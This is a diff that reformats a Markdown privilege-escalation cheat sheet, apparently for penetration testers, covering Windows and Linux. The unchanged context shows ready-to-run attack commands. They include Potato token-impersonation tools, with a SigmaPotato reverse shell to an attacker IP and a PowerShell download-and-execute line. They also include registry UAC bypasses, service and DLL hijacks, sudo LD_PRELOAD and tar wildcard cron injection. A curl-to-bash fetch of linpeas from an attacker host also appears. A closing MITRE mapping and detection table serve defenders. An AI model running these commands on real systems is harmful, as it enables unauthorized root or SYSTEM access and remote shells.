@@ -16,6 +16,7 @@ Before concluding a path is impossible, search first: web search, writeups, PoC/
 Privilege escalation raises access from a low-privilege foothold to SYSTEM/root or administrative context. Windows and Linux have fundamentally different escalation paths. Always enumerate before exploiting — automated tools identify the fastest route.
 
 ## Quick Reference
+
 ```bash
 # Windows — GodPotato (service account → SYSTEM)
 GodPotato.exe -cmd "cmd /c whoami > C:\Windows\Temp\proof.txt"
@@ -39,7 +40,7 @@ sudo -l
 ## MITRE ATT&CK Mapping
 
 | Technique ID | Name | Tools |
-|-------------|------|-------|
+| -------------|------|-------|
 | T1134.001 | Token Impersonation/Theft | GodPotato, PrintSpoofer, SigmaPotato |
 | T1548.002 | Bypass UAC | fodhelper.exe, eventvwr.exe, CMSTPLUA COM |
 | T1574.001 | DLL Search Order Hijacking | Custom DLL placement |
@@ -70,6 +71,7 @@ GodPotato.exe -cmd "powershell -ep bypass -c IEX(New-Object Net.WebClient).Downl
 - Common contexts: IIS AppPool, SQL Server, service accounts
 
 ### PrintSpoofer (Print Spooler Named Pipe)
+
 ```powershell
 # Interactive SYSTEM shell
 PrintSpoofer.exe -i -c cmd
@@ -85,12 +87,14 @@ PrintSpoofer.exe -i -c powershell.exe
 ```
 
 **PrintSpoofer Details:**
+
 - Works on Windows 10, Server 2016 and 2019
 - Exploits Print Spooler service named pipe impersonation
 - Requires: `SeImpersonatePrivilege`
 - May fail if Print Spooler service is disabled (hardened environments)
 
 ### SigmaPotato (Extended GodPotato Fork)
+
 ```powershell
 # Standard SYSTEM execution
 SigmaPotato.exe --revshell -l <ATTACKER_IP> -p 4444
@@ -103,6 +107,7 @@ SigmaPotato.exe "powershell -ep bypass -c Get-Process"
 ```
 
 **SigmaPotato Details:**
+
 - Extended OS support beyond GodPotato
 - Uses .NET reflection for flexibility
 - Same prerequisites: `SeImpersonatePrivilege`
@@ -110,7 +115,7 @@ SigmaPotato.exe "powershell -ep bypass -c Get-Process"
 ### Choosing the Right Potato
 
 | Tool | OS Range | Method | Best For |
-|------|----------|--------|----------|
+| ------|----------|--------|----------|
 | GodPotato | Win 8-11, 2012-2022 | DCOM OXID | Default choice, widest support |
 | PrintSpoofer | Win 10, 2016-2019 | Print Spooler pipe | When Spooler is running |
 | SigmaPotato | Extended range | DCOM + .NET reflection | GodPotato alternative |
@@ -132,6 +137,7 @@ whoami /priv
 ## 2. UAC Bypass Techniques
 
 ### fodhelper.exe Bypass
+
 ```powershell
 # Set registry key to execute payload when fodhelper runs
 reg add HKCU\Software\Classes\ms-settings\Shell\Open\command /d "C:\Windows\Temp\payload.exe" /f
@@ -145,6 +151,7 @@ reg delete HKCU\Software\Classes\ms-settings /f
 ```
 
 ### eventvwr.exe Bypass
+
 ```powershell
 # Set registry hijack for Event Viewer
 reg add HKCU\Software\Classes\mscfile\Shell\Open\command /d "C:\Windows\Temp\payload.exe" /f
@@ -157,6 +164,7 @@ reg delete HKCU\Software\Classes\mscfile /f
 ```
 
 ### CMSTPLUA COM Object Bypass
+
 ```powershell
 # PowerShell COM object UAC bypass
 $com = [Activator]::CreateInstance([Type]::GetTypeFromCLSID("3E5FC7F9-9A51-4367-9063-A120244FBEC7"))
@@ -164,6 +172,7 @@ $com.ShellExec("cmd.exe", "/c C:\Windows\Temp\payload.exe", "", "runas", 0)
 ```
 
 ### UAC Bypass Prerequisites
+
 ```
 - User must be in local Administrators group
 - UAC must NOT be set to "Always Notify" (highest setting)
@@ -176,6 +185,7 @@ $com.ShellExec("cmd.exe", "/c C:\Windows\Temp\payload.exe", "", "runas", 0)
 ## 3. Windows Service Abuse
 
 ### Unquoted Service Paths
+
 ```powershell
 # Find unquoted service paths
 wmic service get name,displayname,pathname,startmode | findstr /i "auto" | findstr /i /v "c:\windows\\" | findstr /i /v """
@@ -192,6 +202,7 @@ sc stop <SERVICE_NAME> && sc start <SERVICE_NAME>
 ```
 
 ### Weak Service Permissions
+
 ```powershell
 # Check service permissions with accesschk
 accesschk.exe /accepteula -uwcqv "<USERNAME>" * | findstr /i "RW"
@@ -210,6 +221,7 @@ SharpUp.exe ModifiableServices
 ```
 
 ### DLL Hijacking
+
 ```powershell
 # Identify DLL search order hijacking opportunities
 # 1. Find services loading missing DLLs (Process Monitor)
@@ -232,6 +244,7 @@ sc stop <SERVICE_NAME> && sc start <SERVICE_NAME>
 ## 4. Linux Privilege Escalation
 
 ### SUID/SGID Binaries
+
 ```bash
 # Find all SUID binaries
 find / -perm -4000 -type f 2>/dev/null | tee suid_<TARGET>.txt
@@ -258,6 +271,7 @@ find / -perm -2000 -type f 2>/dev/null
 ```
 
 ### Sudo Misconfigurations
+
 ```bash
 # Check sudo privileges
 sudo -l
@@ -295,6 +309,7 @@ sudo LD_PRELOAD=/tmp/pe.so <allowed_command>
 ```
 
 ### Linux Capabilities
+
 ```bash
 # Find binaries with capabilities
 getcap -r / 2>/dev/null | tee capabilities_<TARGET>.txt
@@ -314,6 +329,7 @@ getcap -r / 2>/dev/null | tee capabilities_<TARGET>.txt
 ```
 
 ### Cron Job Exploitation
+
 ```bash
 # Enumerate cron jobs
 cat /etc/crontab
@@ -345,6 +361,7 @@ touch -- "--checkpoint-action=exec=sh shell.sh"
 ```
 
 ### Kernel Exploits
+
 ```bash
 # Gather kernel information
 uname -a
@@ -372,6 +389,7 @@ python3 linux-exploit-suggester-2.py | tee kernel_vulns2_<TARGET>.txt
 ## 5. Automated Enumeration Tools
 
 ### winPEAS (Windows)
+
 ```powershell
 # Full enumeration
 winPEASx64.exe | tee C:\Windows\Temp\winpeas.txt
@@ -388,6 +406,7 @@ winPEASx64.exe quiet servicesinfo windowscreds
 ```
 
 ### linPEAS (Linux)
+
 ```bash
 # Full enumeration
 ./linpeas.sh -a 2>&1 | tee linpeas_<TARGET>.txt
@@ -406,6 +425,7 @@ curl -sSL https://<ATTACKER_IP>/linpeas.sh | bash | tee linpeas_<TARGET>.txt
 ```
 
 ### SharpUp (Windows .NET)
+
 ```powershell
 # All checks
 SharpUp.exe audit
@@ -419,6 +439,7 @@ SharpUp.exe TokenPrivileges
 ```
 
 ### BeRoot (Cross-Platform)
+
 ```bash
 # Windows
 beRoot.exe
@@ -432,7 +453,7 @@ python3 beroot.py
 ## Tools & Resources
 
 | Tool | Platform | Purpose | Key Usage |
-|------|----------|---------|-----------|
+| ------|----------|---------|-----------|
 | GodPotato | Windows | DCOM token impersonation | `-cmd "command"` |
 | PrintSpoofer | Windows | Spooler pipe impersonation | `-i -c cmd` |
 | SigmaPotato | Windows | Extended DCOM impersonation | `"command"` |
@@ -443,12 +464,12 @@ python3 beroot.py
 | linux-exploit-suggester | Linux | Kernel exploit identification | Matches kernel version to CVEs |
 | pspy | Linux | Process/cron monitoring (no root) | `./pspy64` |
 | accesschk.exe | Windows | ACL/permission checker | `-uwcqv` service permissions |
-| GTFOBins | Linux | SUID/sudo exploit reference | https://gtfobins.github.io |
+| GTFOBins | Linux | SUID/sudo exploit reference | <https://gtfobins.github.io> |
 
 ## Detection Signatures
 
 | Indicator | Source | Description |
-|-----------|--------|-------------|
+| -----------|--------|-------------|
 | DCOM OXID resolver calls | Network/ETW | GodPotato/SigmaPotato DCOM manipulation |
 | 7045 (Service Install) | System | New service created — service abuse, Potato tools |
 | 4688 + elevated token | Security | Process created with elevated token after impersonation |
